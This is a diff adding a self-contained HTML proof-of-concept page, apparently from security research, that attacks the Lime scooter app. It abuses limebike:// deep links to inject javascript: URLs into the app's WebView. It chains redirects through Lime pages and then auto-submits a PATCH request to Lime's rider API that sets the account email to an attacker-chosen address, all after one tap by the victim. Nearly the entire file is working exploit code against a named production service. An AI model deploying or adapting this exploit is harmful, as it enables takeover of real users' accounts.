@@ -1,0 +1,38 @@
+<!doctype html>
+<html lang="en"><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Open in Lime</title>
+<style>body{font:16px/1.4 system-ui;margin:16px}#links{position:absolute;top:190px;left:16px;right:16px}.btn{display:block;height:66px;line-height:66px;margin:0 0 14px;border-radius:10px;background:#154;color:#fff;text-align:center;text-decoration:none}#msg{color:#b00}</style>
+<p id="msg" style="display:none"></p>
+<div id="links"></div>
+<script>
+// Self-contained F-6 one-tap PoC. Static HTML only: no server-side code, no token or cookie is read or needed.
+// Mode with ?m=<mailbox>: shows a single "Click me" button (t defaults to 'any'). Without m=: a minimal message, no button.
+// Chain: any -> any2 (3 s) -> one -> step2 (3 s POST). Step2 shows "Please wait".
+const q = new URLSearchParams(location.search), mail = q.get('m') || '', t = q.get('t') || 'any', run = q.get('r') || 'r0';
+const API = 'https://web-production.lime.bike';
+const QUIZ = API + '/quiz/quizzes/9?view_source=onboarding';                    // Lime page that redirects to another Lime page
+const FONT = API + '/cdn-cgi/styles/fonts/opensans-400.woff';                   // Lime URL a WebView does not display
+const HERE = location.origin + location.pathname;
+const enc = s => encodeURIComponent(s).replace(/'/g, '%27');
+const open_ = (u, extra) => 'limebike://webview?url_to_open=' + enc(u) + (extra || '');
+const js = (code, host) => open_('javascript://' + (host || 'services.sheerid.com') + '/%0A' + enc(code + ';void 0//'));
+const POST = m => "var f=document.createElement('form');f.method='post';f.action=" + JSON.stringify(API + '/api/rider/v1/users') +
+  ";[['_method','patch']" + (m ? ",['email'," + JSON.stringify(m) + "]" : "") + "].forEach(function(p){var i=document.createElement('input');i.name=p[0];i.value=p[1];f.appendChild(i)});document.documentElement.appendChild(f);f.submit()";
+const T = {
+  // one tap: reset the cookie, then in one turn send the user back to this page in the browser and open the Lime page inside the app
+  one: [['Click me', js("location.href=" + JSON.stringify(FONT) + ";setTimeout(function(){location.href=" + JSON.stringify(HERE + '?t=step2&r=' + enc(run) + '&m=' + enc(mail)) + ";blink.handleDeeplink(" + JSON.stringify(open_(QUIZ)) + ")},1500)")]],
+  // one tap for riders who never opened Lime's quiz: open its first question once, so that the quiz URL redirects, then go on with 'one'
+  any: [['Click me', js("location.href=" + JSON.stringify(HERE + '?t=any2&r=' + enc(run) + '&m=' + enc(mail)) + ";blink.handleDeeplink(" + JSON.stringify(open_(API + '/quiz/quizzes/9/questions/76?view_source=onboarding')) + ")")]],
+  // opened by the app itself; fires the POST link without a tap
+  step2: [['Please wait', js(POST(mail))]],
+};
+if (!mail) {
+  document.getElementById('msg').style.display = 'block';
+  document.getElementById('msg').textContent = 'Missing m= parameter.';
+} else {
+  // only the single button (no email/test/run labels, no other links)
+  (T[t] || []).forEach(([label, href]) => { const a = document.createElement('a'); a.className = 'btn'; a.textContent = label; a.href = href; document.getElementById('links').appendChild(a); });
+  if (t === 'any2') setTimeout(() => { location.href = T.one[0][1]; }, 3000);
+  if (t === 'step2') setTimeout(() => { location.href = T.step2[0][1]; }, 3000);
+}
+</script></html>
